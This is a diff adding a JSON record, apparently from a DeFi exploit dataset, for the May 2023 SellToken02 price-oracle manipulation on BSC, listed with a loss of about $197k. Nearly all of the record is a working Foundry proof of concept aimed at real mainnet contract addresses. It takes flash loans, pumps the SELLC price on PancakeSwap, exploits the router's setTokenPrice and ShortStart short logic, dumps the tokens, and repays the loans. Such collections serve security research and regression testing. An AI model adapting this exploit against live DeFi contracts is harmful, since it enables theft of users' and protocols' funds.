@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230513_selltoken02",
+  "slug": "selltoken02_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "SellToken02",
+  "attack_date": "2023-05-13",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "SellToken02 - Price Manipulation - Lost: ~$197k - Lost: ~$197k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BlockSecTeam/status/1657324561577435136\n// @TX\n// https://explorer.phalcon.xyz/tx/bsc/0x7d04e953dad4c880ad72b655a9f56bc5638bf4908213ee9e74360e56fa8d7c6a\n// @Summary\n// Just use `getAmountOut` as token price\n\ninterface ISellTokenRouter {\n    function ShortStart(address coin, address addr, uint256 terrace) external payable;\n    function withdraw(\n        address token\n    ) external;\n    function setTokenPrice(\n        address _token\n    ) external;\n    function getToken2Price(address token, address bnbOrUsdt, uint256 bnb) external returns (uint256);\n}\n\ncontract SellTokenExp is Test, IDODOCallee {\n    IDPPOracle oracle1 = IDPPOracle(0xFeAFe253802b77456B4627F8c2306a9CeBb5d681);\n    ISellTokenRouter s_router = ISellTokenRouter(0x57Db19127617B77c8abd9420b5a35502b59870D6);\n    IERC20 SELLC = IERC20(0xa645995e9801F2ca6e2361eDF4c2A138362BADe4);\n    IPancakeRouter p_router = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E));\n    IWBNB wbnb = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 28_168_034);\n        deal(address(wbnb), address(this), 10 ether);\n        payable(0x0).transfer(address(this).balance);\n    }\n\n    function testExp() external {\n        oracle1.flashLoan(wbnb.balanceOf(address(oracle1)), 0, address(this), bytes(\"a123456789012345678901234567890\"));\n        vm.warp(block.timestamp + 100);\n\n        oracle1.flashLoan(wbnb.balanceOf(address(oracle1)), 0, address(this), bytes(\"abc\"));\n\n        emit log_named_decimal_uint(\"WBNB total profit\", wbnb.balanceOf(address(this)) - 10 ether, 18);\n    }\n\n    function DPPFlashLoanCall(address sender, uint256 baseAmount, uint256 quoteAmount, bytes calldata data) external {\n        uint256 balance = wbnb.balanceOf(address(this));\n        if (data.length > 20) {\n            balance -= 10 ether;\n        }\n        //emit log_named_decimal_uint(\"WBNB before\", wbnb.balanceOf(address(this)), 18);\n        uint256 swap_balance = balance * 99 / 100;\n        uint256 short_balance = balance - swap_balance;\n        wbnb.withdraw(short_balance);\n        // 1. lift price\n        address[] memory path = new address[](2);\n        path[0] = address(wbnb);\n        path[1] = address(SELLC);\n        wbnb.approve(address(p_router), type(uint256).max);\n        SELLC.approve(address(p_router), type(uint256).max);\n        //emit log_named_decimal_uint(\"SELLC price before\", s_router.getToken2Price(address(SELLC), address(wbnb), 1 ether), 18);\n        p_router.swapExactTokensForTokens(swap_balance, 0, path, address(this), block.timestamp + 1000);\n        //emit log_named_decimal_uint(\"swap_balance:  \", s_router.getToken2Price(address(SELLC), address(wbnb), 1 ether), 18);\n\n        // 2. short SELLC\n        if (data.length > 20) {\n            s_router.setTokenPrice(address(SELLC));\n            //emit log_named_decimal_uint(\"SELLC price before\", s_router.getToken2Price(address(SELLC), address(wbnb), 1 ether), 18);\n        } else {\n            //emit log_named_decimal_uint(\"SELLC price after\", s_router.getToken2Price(address(SELLC), address(wbnb), 1 ether), 18);\n            s_router.ShortStart{value: address(this).balance}(address(SELLC), address(this), 1);\n        }\n\n        // 3. drop price\n        path[0] = address(SELLC);\n        path[1] = address(wbnb);\n        p_router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            SELLC.balanceOf(address(this)), 0, path, address(this), block.timestamp + 1000\n        );\n        //emit log_named_decimal_uint(\"WBNB after\", wbnb.balanceOf(address(this)), 18);\n        //emit log_named_decimal_uint(\"SELLC price after\", s_router.getToken2Price(address(SELLC), address(wbnb), 1 ether), 18);\n        // 4. end short\n        if (data.length < 20) {\n            s_router.withdraw(address(SELLC));\n            wbnb.deposit{value: address(this).balance}();\n            wbnb.transfer(address(oracle1), balance);\n            //emit log_named_decimal_uint(\"WBNB profit this time\", wbnb.balanceOf(address(this)), 18);\n        } else {\n            wbnb.deposit{value: address(this).balance}();\n            wbnb.transfer(address(oracle1), balance);\n            emit log_named_decimal_uint(\"WBNB cost first\", 10 ether - wbnb.balanceOf(address(this)), 18);\n        }\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-05/SellToken_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$197k"
+  }
+}
